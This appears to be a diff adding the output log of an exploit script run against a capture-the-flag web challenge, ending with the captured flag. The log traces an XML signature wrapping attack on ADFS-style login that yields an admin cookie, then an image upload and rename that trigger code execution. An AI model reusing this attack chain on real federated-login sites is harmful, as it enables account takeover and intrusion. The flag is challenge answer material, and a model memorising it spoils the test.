@@ -1,0 +1,15 @@
+[+] wctx ok, wtrealm: https://web-technical-debt-a5c23b341b7bcd8e-global.challs.brunnerne.xyz
+[+] fresh wresult: 4385 chars
+[*] issuer: https://adfs-technical-debt-a5c23b341b7bcd8e-global.challs.brunnerne.xyz/adfs/services/trust
+[+] evil wresult: 6520 bytes
+[*] POST wresult: 302 | Location: /
+[+] XSW OK — admin cookie
+[*] home: 200 len: 6532
+[*] /News/Admin: 200
+[*] UploadImage: 302 -> /News/Admin
+[+] image guids: ['ace89cde-3e17-459f-86ac-b755339123c7']
+[*] RenameImage: 302 -> /News/Admin
+[*] trigger /News/Image/{id}: 404 (404 = clean exec)
+[*] GET /f.txt: 200
+
+[++] FLAG: brunner{w3ll_4_l34st_1t_1s_1n_4_c0nt41n3r}
